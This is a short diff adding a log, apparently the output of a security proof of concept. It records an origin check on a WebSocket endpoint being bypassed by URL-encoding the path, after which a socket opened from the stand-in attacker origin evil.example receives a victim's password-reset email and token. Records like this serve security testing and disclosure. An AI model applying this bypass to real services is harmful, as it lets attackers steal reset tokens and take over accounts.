@@ -1,0 +1,6 @@
+exit code 0
+[control] Origin http://evil.example -> /api/events : HTTP 403
+[bypass]  Origin http://evil.example -> /%61pi/events : HTTP 101
+  victim receives mail with subject 'Password reset TOKEN-O7J6ZHEP'
+  foreign-origin socket received: Subject='Password reset TOKEN-O7J6ZHEP' From='alice@corp.example' Snippet='Your password reset token is TOKEN-O7J6ZHEP'
+PROOF: OK
